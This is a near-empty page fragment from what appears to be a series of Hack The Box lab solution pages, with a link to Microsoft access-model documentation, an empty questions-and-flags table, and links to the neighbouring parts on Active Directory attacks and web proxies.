+- [Microsoft Security Documentation: Enterprise Access Model](https://learn.microsoft.com/en-us/security/privileged-access-workstations/privileged-access-access-model) — Privileged access management guidance
+
+ Fast Lab Solutions & Flags Summary Cheatsheet Component 
+
+Exercise Summary
+
+### Questions & Targets Summary
+
+        Quick reference table of questions, target commands, and checkpoints covered in this module.
+      
+
+0 Questions
+
+| Page / # | Lab Question | Flag / Answer | Walkthrough |
+
+ Bottom Series Next/Previous Controls 
+
+← Previous in series HTB Labs: Part 12 - Active Directory Enumeration & Attacks - Full Solutions
+Next in series → HTB Labs: Part 14 - Using Web Proxies - Full Solutions
